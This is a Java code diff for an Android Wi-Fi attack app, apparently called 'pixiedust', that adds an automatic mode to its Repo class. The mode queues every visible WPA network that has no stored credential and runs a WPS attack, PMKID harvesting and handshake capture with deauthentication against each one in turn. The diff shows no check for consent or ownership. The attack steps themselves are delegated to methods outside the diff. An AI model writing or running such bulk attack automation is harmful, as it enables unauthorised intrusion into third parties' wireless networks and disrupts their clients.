@@ -38,6 +38,7 @@ import java.util.regex.Pattern;
 import org.json.JSONArray;
 import org.json.JSONObject;
 
+import ma.pixiedust.app.R;
 import ma.pixiedust.app.core.Data.AccessPoint;
 import ma.pixiedust.app.core.Data.AutoOutcome;
 import ma.pixiedust.app.core.Data.Capture;
@@ -47,6 +48,7 @@ import ma.pixiedust.app.core.Data.DriverStep;
 import ma.pixiedust.app.core.Data.ScanOutcome;
 import ma.pixiedust.app.core.Data.Stage;
 import ma.pixiedust.app.core.Data.Verify;
+import ma.pixiedust.app.service.AttackService;
 import ma.pixiedust.app.usb.UsbOtg;
 
 /**
@@ -86,6 +88,11 @@ public final class Repo {
         thread.setDaemon(true);
         return thread;
     });
+    private final ExecutorService autoExecutor = Executors.newSingleThreadExecutor(r -> {
+        Thread thread = new Thread(r, "pixie-auto");
+        thread.setDaemon(true);
+        return thread;
+    });
     private final Handler main = new Handler(Looper.getMainLooper());
     private final List<Listener> listeners = new CopyOnWriteArrayList<>();
 
@@ -117,6 +124,11 @@ public final class Repo {
     public volatile boolean auditing;
     /** Continuous fast GPS-tagged scan from the walk screen. */
     public volatile boolean walking;
+    /** Background queue that runs one automatic WPA operation per visible network. */
+    public volatile boolean autoAttacking;
+    public volatile String autoStatus = "";
+    private volatile boolean autoStopRequested;
+    private volatile Thread autoThread;
     public volatile String walkSavedPath = "";
     private volatile WalkData.Session walkSession;
     private volatile boolean gpsFixValid;
@@ -155,7 +167,7 @@ public final class Repo {
         public void run() {
             try {
                 if (foreground && !scanning && !attacking && !capturing && !harvestingPmkid
-                        && !auditing && !walking) {
+                        && !auditing && !walking && !autoAttacking) {
                     if (countdown > 0) {
                         countdown--;
                     } else {
@@ -226,6 +238,205 @@ public final class Repo {
         fire();
     }
 
+    // ------------------------------------------------------------- auto attack
+
+    public void startAutoAttack() {
+        if (autoAttacking || scanning || attacking || capturing || harvestingPmkid
+                || auditing || walking) {
+            return;
+        }
+        autoAttacking = true;
+        autoStopRequested = false;
+        autoStatus = context.getString(R.string.auto_status_start);
+        error = null;
+        fire();
+        AttackService.start(context);
+        autoExecutor.submit(this::runAutoAttack);
+    }
+
+    public void stopAutoAttack() {
+        if (!autoAttacking) {
+            return;
+        }
+        autoStopRequested = true;
+        autoStatus = context.getString(R.string.auto_status_stop);
+        if (attacking) {
+            cancelAttack();
+        }
+        if (capturing) {
+            cancelCapture();
+        }
+        if (harvestingPmkid) {
+            cancelPmkidHarvest();
+        }
+        fire();
+    }
+
+    private void runAutoAttack() {
+        autoThread = Thread.currentThread();
+        boolean stopped = false;
+        boolean noTargets = false;
+        try {
+            List<AccessPoint> targets = new ArrayList<>();
+            Set<String> seen = new HashSet<>();
+            for (AccessPoint ap : accessPoints) {
+                if (ap == null || ap.bssid == null || ap.bssid.isEmpty()) {
+                    continue;
+                }
+                if (ap.channel < 1 || ap.channel > 14 || ap.isHidden() || !isWpa(ap)) {
+                    continue;
+                }
+                if (!seen.add(ap.bssid.toUpperCase(Locale.US))) {
+                    continue;
+                }
+                if (history.knownCredential(ap.bssid) != null) {
+                    continue;
+                }
+                targets.add(ap);
+            }
+            int total = targets.size();
+            if (total == 0) {
+                noTargets = true;
+                return;
+            }
+            String hidden = context.getString(R.string.scan_hidden);
+            for (int i = 0; i < total; i++) {
+                if (autoStopRequested) {
+                    stopped = true;
+                    break;
+                }
+                AccessPoint ap = targets.get(i);
+                String name = ap.displayName(hidden);
+                if (history.knownCredential(ap.bssid) != null) {
+                    continue;
+                }
+
+                if (ap.canAttack()) {
+                    setAutoStatus(context.getString(R.string.auto_status_progress,
+                            i + 1, total, name,
+                            context.getString(R.string.auto_action_wps)));
+                    startAttack(ap, prefs.deepMode(), prefs.liveVerify());
+                    waitAutoStep(300_000L);
+                    if (autoStopRequested) {
+                        stopped = true;
+                        break;
+                    }
+                    if (history.knownCredential(ap.bssid) != null) {
+                        continue;
+                    }
+                }
+
+                boolean pmkidSaved = false;
+                if (ap.canPmkid()) {
+                    setAutoStatus(context.getString(R.string.auto_status_progress,
+                            i + 1, total, name,
+                            context.getString(R.string.auto_action_pmkid)));
+                    startPmkidAttack(ap, 20);
+                    waitAutoStep(30_000L);
+                    if (autoStopRequested) {
+                        stopped = true;
+                        break;
+                    }
+                    pmkidSaved = pmkidResultFor(ap.bssid)
+                            && pmkid != null && pmkid.harvested && pmkid.hasFile();
+                    if (history.knownCredential(ap.bssid) != null) {
+                        continue;
+                    }
+                }
+
+                if (!pmkidSaved && !hasHandshakeHistory(ap.bssid)) {
+                    setAutoStatus(context.getString(R.string.auto_status_progress,
+                            i + 1, total, name,
+                            context.getString(R.string.auto_action_handshake)));
+                    captureHandshake(ap, 25, true);
+                    waitAutoStep(45_000L);
+                    if (autoStopRequested) {
+                        stopped = true;
+                        break;
+                    }
+                }
+            }
+        } catch (InterruptedException e) {
+            Thread.currentThread().interrupt();
+            stopped = true;
+        } catch (Throwable t) {
+            addLog("Auto attack error: " + message(t));
+        } finally {
+            if (attacking) {
+                cancelAttack();
+            }
+            if (capturing) {
+                cancelCapture();
+            }
+            if (harvestingPmkid) {
+                cancelPmkidHarvest();
+            }
+            boolean wasStopped = stopped || autoStopRequested;
+            autoThread = null;
+            autoAttacking = false;
+            autoStopRequested = false;
+            if (noTargets) {
+                autoStatus = context.getString(R.string.auto_none);
+            } else {
+                autoStatus = context.getString(wasStopped
+                        ? R.string.auto_status_stopped : R.string.auto_status_finished);
+            }
+            AttackService.stop(context);
+            fire();
+        }
+    }
+
+    private void setAutoStatus(String status) {
+        autoStatus = status;
+        fire();
+    }
+
+    private void waitAutoStep(long maxMs) throws InterruptedException {
+        long deadline = System.currentTimeMillis() + maxMs;
+        while (System.currentTimeMillis() < deadline) {
+            if (!attacking && !capturing && !harvestingPmkid) {
+                return;
+            }
+            if (autoStopRequested) {
+                return;
+            }
+            Thread.sleep(200L);
+        }
+        if (autoStopRequested) {
+            return;
+        }
+        if (attacking) {
+            cancelAttack();
+        } else if (capturing) {
+            cancelCapture();
+        } else if (harvestingPmkid) {
+            cancelPmkidHarvest();
+        }
+        long grace = System.currentTimeMillis() + 5_000L;
+        while (System.currentTimeMillis() < grace
+                && (attacking || capturing || harvestingPmkid)) {
+            Thread.sleep(100L);
+        }
+    }
+
+    private boolean hasHandshakeHistory(String bssid) {
+        if (bssid == null || bssid.isEmpty()) {
+            return false;
+        }
+        for (HistoryStore.Entry entry : history.all()) {
+            if (entry.isHandshake() && bssid.equalsIgnoreCase(entry.bssid)) {
+                return true;
+            }
+        }
+        return false;
+    }
+
+    private static boolean isWpa(AccessPoint ap) {
+        String enc = ap == null || ap.encryption == null
+                ? "" : ap.encryption.toUpperCase(Locale.US);
+        return enc.contains("WPA");
+    }
+
     private void fire() {
         main.post(() -> {
             for (Listener listener : listeners) {
@@ -243,9 +454,11 @@ public final class Repo {
     // ------------------------------------------------------------------- scans
 
     public void triggerScan(boolean awaitPermission) {
-        if (scanning || attacking || capturing || harvestingPmkid || auditing || walking) {
+        if (scanning || attacking || capturing || harvestingPmkid || auditing || walking
+                || autoAttacking) {
             return;
         }
+        autoStatus = "";
         scanning = true;
         error = null;
         fire();
@@ -428,7 +641,8 @@ public final class Repo {
     }
 
     public void startWalk() {
-        if (walking || scanning || attacking || capturing || harvestingPmkid || auditing) {
+        if (walking || scanning || attacking || capturing || harvestingPmkid || auditing
+                || autoAttacking) {
             return;
         }
         error = null;
@@ -645,7 +859,8 @@ public final class Repo {
     // ------------------------------------------------------------------ attack
 
     public void startAttack(AccessPoint accessPoint, boolean deep, boolean autoVerify) {
-        if (auditing || walking) {
+        if (auditing || walking
+                || (autoAttacking && Thread.currentThread() != autoThread)) {
             return;
         }
         cancelCurrent();
@@ -830,7 +1045,8 @@ public final class Repo {
     public void captureHandshake(final AccessPoint accessPoint, final int timeoutSeconds,
                                  final boolean deauth) {
         if (accessPoint == null || scanning || attacking || capturing || harvestingPmkid
-                || auditing || walking) {
+                || auditing || walking
+                || (autoAttacking && Thread.currentThread() != autoThread)) {
             return;
         }
         capturing = true;
@@ -935,7 +1151,8 @@ public final class Repo {
      */
     public void startPmkidAttack(final AccessPoint accessPoint, final int timeoutSeconds) {
         if (accessPoint == null || scanning || attacking || capturing || harvestingPmkid
-                || auditing || walking) {
+                || auditing || walking
+                || (autoAttacking && Thread.currentThread() != autoThread)) {
             return;
         }
         harvestingPmkid = true;
@@ -1030,7 +1247,7 @@ public final class Repo {
      */
     private boolean beginAudit(AccessPoint accessPoint, String tool) {
         if (accessPoint == null || scanning || attacking || capturing
-                || harvestingPmkid || auditing || walking) {
+                || harvestingPmkid || auditing || walking || autoAttacking) {
             return false;
         }
         auditing = true;
@@ -1720,6 +1937,7 @@ public final class Repo {
 
     public void handleUsbDetached() {
         main.post(() -> {
+            autoStopRequested = true;
             addLog("USB adapter disconnected.");
             bridge.cancelScan();
             Future<?> task = running;
@@ -1742,11 +1960,13 @@ public final class Repo {
     public void shutdown() {
         main.removeCallbacks(ticker);
         walking = false;
+        autoStopRequested = true;
         bridge.cancelScan();
         Future<?> task = running;
         if (task != null) {
             task.cancel(true);
         }
+        autoExecutor.shutdownNow();
         engine.submit(this::closeSession);
         engine.shutdown();
     }
